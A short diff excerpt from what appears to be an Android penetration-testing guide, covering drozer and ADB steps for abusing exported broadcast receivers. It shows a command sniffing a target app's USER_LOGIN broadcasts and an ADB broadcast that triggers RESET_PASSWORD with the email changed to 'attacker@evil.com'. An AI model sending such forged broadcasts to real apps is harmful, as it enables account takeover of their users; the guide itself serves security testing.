@@ -81,7 +81,7 @@ run app.broadcast.sniff --action com.target.app.USER_LOGIN
 
 # Via ADB
 adb shell am broadcast -a com.target.app.RESET_PASSWORD \
-  --es email "<EMAIL-REDACTED>"
+  --es email "attacker@evil.com"
 ```
 
 ### Step 4: Test Content Providers
